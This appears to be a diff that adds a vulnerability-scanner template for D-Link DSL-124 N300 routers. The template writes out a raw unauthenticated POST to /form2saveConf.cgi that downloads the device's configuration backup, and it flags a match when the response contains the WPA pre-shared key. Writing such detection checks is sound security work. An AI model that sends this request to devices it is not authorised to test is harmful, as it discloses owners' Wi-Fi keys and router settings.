@@ -1,0 +1,30 @@
+id: dlink-n300-backup
+info:
+  name: DSL-124 Wireless N300 ADSL2+ - Backup File Disclosure
+  severity: high
+  tags:
+  - dsl
+  - d-link
+  - disclosure
+  - backup
+  - vuln
+requests:
+- raw:
+  - 'POST /form2saveConf.cgi HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    submit.htm?saveconf.htm=Back+Settings
+
+    '
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - status_code == 200
+    - contains(body, "WLAN_WPA_PSK", "Config")
+    - contains(content_type, "application/octet-stream")
+    condition: and
